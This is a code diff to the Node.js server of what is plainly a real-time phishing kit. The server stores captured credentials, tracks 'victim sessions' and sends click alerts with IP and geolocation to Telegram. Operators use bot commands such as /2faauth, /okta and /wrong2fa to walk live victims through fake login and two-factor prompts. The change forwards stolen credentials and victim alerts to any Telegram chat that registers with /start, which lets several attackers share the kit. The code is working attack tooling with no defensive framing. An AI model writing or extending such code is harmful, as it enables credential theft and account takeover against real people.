@@ -18,6 +18,27 @@ const PUBLIC_DIR = path.join(__dirname, 'public');
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || '';
 
+// Extra alert recipients: anyone who sends /start to the bot is added
+// (persisted in alert-chats.json) and receives all alerts + can use commands.
+const ALERT_CHATS_FILE = path.join(__dirname, 'alert-chats.json');
+function loadAlertChats() {
+  try {
+    const list = JSON.parse(fs.readFileSync(ALERT_CHATS_FILE, 'utf8'));
+    if (Array.isArray(list)) return list.map(String);
+  } catch (_) {}
+  return [];
+}
+function saveAlertChats(list) {
+  try {
+    fs.writeFileSync(ALERT_CHATS_FILE, JSON.stringify(list, null, 2));
+  } catch (e) {
+    console.error('[!] Cannot save alert chats:', e.message);
+  }
+}
+function alertChatIds() {
+  return [...new Set([String(TELEGRAM_CHAT_ID), ...loadAlertChats()].filter(Boolean))];
+}
+
 /* ---------------- credential store ---------------- */
 
 function loadCredentials() {
@@ -147,6 +168,13 @@ async function tg(method, body, retries = 4) {
   }
 }
 
+async function broadcast(body) {
+  // Send a message to every registered chat (primary + friends)
+  for (const chatId of alertChatIds()) {
+    await tg('sendMessage', Object.assign({}, body, { chat_id: chatId }));
+  }
+}
+
 function actionKeyboard(id) {
   return {
     inline_keyboard: [
@@ -181,8 +209,7 @@ function actionKeyboard(id) {
 
 async function sendCaptureMessage(text, id) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
-  await tg('sendMessage', {
-    chat_id: TELEGRAM_CHAT_ID,
+  await broadcast({
     text,
     parse_mode: 'HTML',
     reply_markup: actionKeyboard(id)
@@ -248,13 +275,12 @@ async function handleCommand(msg) {
   const actKey = COMMAND_MAP[cmd];
   if (!actKey) return;
   if (!lastSessionId || !sessions.has(lastSessionId)) {
-    await tg('sendMessage', { chat_id: TELEGRAM_CHAT_ID, text: 'ℹ️ No active victim session yet.' });
+    await broadcast({ text: 'ℹ️ No active victim session yet.' });
     return;
   }
   sessions.get(lastSessionId).action = ACTIONS[actKey].act;
   console.log(`[*] Attacker command /${cmd} -> ${ACTIONS[actKey].act} (session ${lastSessionId})`);
-  await tg('sendMessage', {
-    chat_id: TELEGRAM_CHAT_ID,
+  await broadcast({
     text: `⚡ <b>${ACTIONS[actKey].label}</b>\n<i>(applied to the latest session)</i>`,
     parse_mode: 'HTML'
   });
@@ -277,13 +303,28 @@ async function pollTelegram() {
           tgOffset = upd.update_id + 1;
           if (upd.callback_query) {
             await handleCallback(upd.callback_query);
-          } else if (
-            upd.message &&
-            upd.message.text &&
-            upd.message.text.startsWith('/') &&
-            String(upd.message.chat.id) === String(TELEGRAM_CHAT_ID)
-          ) {
-            await handleCommand(upd.message);
+          } else if (upd.message && upd.message.text) {
+            const chatId = String(upd.message.chat.id);
+            const cmd = upd.message.text.split(/[@\s]/)[0].toLowerCase();
+            if (alertChatIds().includes(chatId)) {
+              if (cmd !== '/start' && upd.message.text.startsWith('/')) {
+                await handleCommand(upd.message);
+              }
+            } else if (cmd === '/start' || cmd === '/join') {
+              // New operator: register and confirm
+              const list = loadAlertChats();
+              if (!list.includes(chatId)) {
+                list.push(chatId);
+                saveAlertChats(list);
+                console.log(`[+] New alert recipient registered: ${chatId}`);
+              }
+              await tg('sendMessage', {
+                chat_id: chatId,
+                text: '✅ You will now receive victim alerts.\n' +
+                      'Commands: /2faauth /2faphone /2fawhatsapp /2faemail /ipv4 /deviceverify /phoneverify /sso /okta /done /kick /wrongpassword /wrong2fa'
+              });
+            }
+            // Messages from unregistered chats are ignored
           }
         }
       }
@@ -310,8 +351,7 @@ function realIp(req) {
 async function notifyClick(ip, ua) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
   const geo = await lookupGeo(ip);
-  await tg('sendMessage', {
-    chat_id: TELEGRAM_CHAT_ID,
+  await broadcast({
     text:
       `👀 <b>Someone clicked Accept Invitation</b>\n` +
       `IP: <code>${ip}</code>\n` +
